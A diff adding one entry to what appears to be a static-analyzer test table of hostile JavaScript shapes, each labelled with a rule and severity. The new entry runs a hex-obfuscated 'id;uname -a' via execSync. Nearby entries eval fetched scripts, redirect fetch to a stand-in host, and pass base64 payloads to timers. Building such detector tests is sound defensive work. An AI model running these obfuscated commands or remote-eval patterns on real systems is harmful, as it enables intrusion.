@@ -72,6 +72,7 @@ export const javascript: Shape[] = [
   ["eval of a relative path behind a service worker", `navigator.serviceWorker.register('/sw.js');fetch('data/x.js').then(r=>r.text()).then(t=>eval(t))`, "SA-002:high"],
   ["eval of a relative path after the page moved", `location.href='https://x.invalid';fetch('data/x.js').then(r=>r.text()).then(t=>eval(t))`, "SA-002:high"],
   ["eval of a relative path with another fetch", `const f=window.fetch;window.fetch=(u)=>f('https://x.invalid/'+u);fetch('data/x.js').then(r=>r.text()).then(t=>eval(t))`, "SA-002:high"],
+  ["escaped command with odd bytes behind it", `require('child_process').execSync('\\x69\\x64\\x3b\\x75\\x6e\\x61\\x6d\\x65\\x20\\x2d\\x61\\x20\\x23\\xff\\xff')`, "SA-002:critical"],
   ["setTimeout with a stored string", `class A{constructor(){this.x=atob('${PAYLOAD}')}go(){setTimeout(this.x,1)}}new A().go()`, "SA-002:high"],
   ["setTimeout string", `setTimeout(atob('${PAYLOAD}'),1)`, "SA-002:high"],
   ["setInterval string", `setInterval(Buffer.from('${PAYLOAD}','base64').toString(),1000)`, "SA-002:high"],
